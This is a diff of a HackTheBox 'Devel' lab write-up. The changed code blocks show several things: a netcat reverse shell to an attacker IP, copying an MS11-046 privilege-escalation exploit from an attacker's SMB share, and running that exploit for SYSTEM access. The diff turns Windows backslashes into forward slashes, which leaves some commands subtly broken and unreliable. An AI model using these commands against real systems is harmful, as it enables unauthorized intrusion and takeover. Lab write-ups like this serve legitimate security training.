@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Devel HackTheBox Easy Windows machine writeup covering SMB enumeration and privilege escalation, with practical commands, foothold analysis, and privilege escalation notes.
 icon: windows
@@ -145,7 +145,7 @@ put nc.exe
 From the webshell, we locate the **`nc.exe`** file on the target server:
 
 ```powershell
-dir /s C:\nc.exe
+dir /s C:/nc.exe
 ```
 
 ### **Mise en place du reverse shell**
@@ -163,7 +163,7 @@ rlwrap nc -nvlp 443
 From the target machine, we execute the following command via the webshell:
 
 ```powershell
-C:\inetpub\wwwroot\nc.exe -e cmd 10.10.14.26 443
+C:/inetpub/wwwroot/nc.exe -e cmd 10.10.14.26 443
 ```
 
 <figure><img src="../../../.gitbook/assets/image (2518).png" alt=""><figcaption></figcaption></figure>
@@ -194,7 +194,7 @@ This allows us to know that the machine may be vulnerable to some known faults, 
 
 {% embed url="https://github.com/SecWiki/windows-kernel-exploits/tree/master/MS11-046" %}
 
-> Vulnerability **MS11-046** allows an attacker to run remotely with privileges **NT AUTHORITY\SYSTEM** via the SMB service. To exploit this vulnerability, we will transfer and run a malicious file to the target machine.
+> Vulnerability **MS11-046** allows an attacker to run remotely with privileges **NT AUTHORITY/SYSTEM** via the SMB service. To exploit this vulnerability, we will transfer and run a malicious file to the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2525).png" alt=""><figcaption></figcaption></figure>
 
@@ -211,7 +211,7 @@ smbserver.py share $(pwd) -smb2support
 From the target machine, we copied the malicious file using the SMB command:
 
 ```powershell
-copy \\10.10.14.26\share\ms11-046.exe ms11.exe
+copy //10.10.14.26/share/ms11-046.exe ms11.exe
 ```
 
 <figure><img src="../../../.gitbook/assets/image (2528).png" alt=""><figcaption></figcaption></figure>
@@ -221,7 +221,7 @@ copy \\10.10.14.26\share\ms11-046.exe ms11.exe
 Once the file is transferred, we run **ms11-046.exe** on the target machine to exploit the vulnerability and get a shell with SYSTEM privileges. To do this, we use the following command:
 
 ```powershell
-.\ms11.exe
+./ms11.exe
 ```
 
 <figure><img src="../../../.gitbook/assets/image (2529).png" alt=""><figcaption></figcaption></figure>
